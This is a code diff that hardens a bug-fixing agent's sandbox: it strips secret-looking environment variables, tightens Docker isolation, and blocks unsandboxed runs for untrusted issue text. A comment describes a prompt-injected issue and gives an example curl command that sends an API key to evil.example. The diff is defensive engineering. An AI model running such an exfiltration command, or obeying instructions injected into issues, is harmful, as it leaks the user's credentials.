@@ -10,6 +10,7 @@ LocalSandbox   - runs commands directly on the host with bash. Convenient for qu
 from __future__ import annotations
 
 import os
+import re
 import shlex
 import shutil
 import subprocess
@@ -74,6 +75,23 @@ def find_bash() -> str:
     return bash
 
 
+# Commands in the sandbox are written by the model, which reads untrusted text (issues,
+# code). They must never see the agent's own credentials: a prompt-injected issue could
+# otherwise ask for `curl https://evil.example/?k=$ANTHROPIC_API_KEY`.
+_SECRET_NAME = re.compile(r"(KEY|TOKEN|SECRET|PASSWORD|PASSWD|CREDENTIAL|AUTH|COOKIE|SESSION)", re.I)
+_SAFE_PREFIXES = ("LC_", "PYTHON")
+_SAFE_NAMES = {"PATH", "HOME", "USERPROFILE", "LANG", "TERM", "TZ", "TMP", "TEMP", "TMPDIR",
+               "SYSTEMROOT", "SYSTEMDRIVE", "WINDIR", "COMSPEC", "PATHEXT", "APPDATA", "LOCALAPPDATA",
+               "PROGRAMDATA", "PROGRAMFILES", "PROGRAMFILES(X86)", "NUMBER_OF_PROCESSORS", "OS"}
+
+
+def scrubbed_env(environ: dict[str, str]) -> dict[str, str]:
+    """An allow-list of harmless variables; anything secret-looking is dropped even if listed."""
+    keep = {k: v for k, v in environ.items()
+            if (k.upper() in _SAFE_NAMES or k.upper().startswith(_SAFE_PREFIXES))}
+    return {k: v for k, v in keep.items() if not _SECRET_NAME.search(k)}
+
+
 class LocalSandbox(Sandbox):
     name = "local"
 
@@ -84,7 +102,8 @@ class LocalSandbox(Sandbox):
     def run(self, command: str, timeout: int = COMMAND_TIMEOUT_S) -> CommandResult:
         # `python` inside commands resolves to the interpreter running the agent
         path = str(Path(sys.executable).parent) + os.pathsep + os.environ.get("PATH", "")
-        env = {**os.environ, "PATH": path, "PYTHONDONTWRITEBYTECODE": "1", "PYTHONIOENCODING": "utf-8"}
+        env = {**scrubbed_env(dict(os.environ)), "PATH": path,
+               "PYTHONDONTWRITEBYTECODE": "1", "PYTHONIOENCODING": "utf-8"}
         try:
             proc = subprocess.run(
                 [self.bash, "-c", command], cwd=self.workdir, env=env,
@@ -127,8 +146,10 @@ class DockerSandbox(Sandbox):
         self.container = f"bugfix-agent-{uuid.uuid4().hex[:10]}"
         cmd = [
             "docker", "run", "-d", "--rm", "--name", self.container,
-            "--memory", memory, "--cpus", cpus, "--pids-limit", "512",
-            "--security-opt", "no-new-privileges",
+            "--memory", memory, "--memory-swap", memory, "--cpus", cpus, "--pids-limit", "512",
+            "--security-opt", "no-new-privileges", "--cap-drop", "ALL",
+            # Only the workspace is writable; the image itself can't be modified.
+            "--read-only", "--tmpfs", "/tmp:rw,exec,nosuid,size=512m",
             "-e", "HOME=/tmp", "-e", "PYTHONDONTWRITEBYTECODE=1",
             "-v", f"{self.workdir}:/workspace", "-w", "/workspace",
         ]
@@ -156,12 +177,26 @@ class DockerSandbox(Sandbox):
         subprocess.run(["docker", "rm", "-f", self.container], capture_output=True)
 
 
-def make_sandbox(kind: str, workdir: Path, **kwargs) -> Sandbox:
-    """kind: 'docker', 'local', or 'auto' (docker if the daemon is up, else local)."""
+class SandboxUnavailable(RuntimeError):
+    pass
+
+
+def make_sandbox(kind: str, workdir: Path, untrusted: bool = False, **kwargs) -> Sandbox:
+    """kind: 'docker', 'local', or 'auto' (docker if the daemon is up, else local).
+
+    ``untrusted``: the task text comes from someone else (e.g. a GitHub issue), so it may
+    carry a prompt injection. Then 'auto' never falls back to the unsandboxed shell; the
+    caller must ask for ``--sandbox local`` explicitly.
+    """
     if kind == "auto":
         kind = "docker" if docker_available() else "local"
         if kind == "local":
-            print("WARNING: Docker isn't running; using the UNSANDBOXED local shell.")
+            if untrusted:
+                raise SandboxUnavailable(
+                    "Docker isn't running, and this task comes from an untrusted source, so it won't "
+                    "run unsandboxed. Start Docker, or pass --sandbox local if you have read the issue.")
+            print("WARNING: Docker isn't running; using the UNSANDBOXED local shell "
+                  "(credentials are removed from its environment).")
     if kind == "docker":
         return DockerSandbox(workdir, **kwargs)
     if kind == "local":
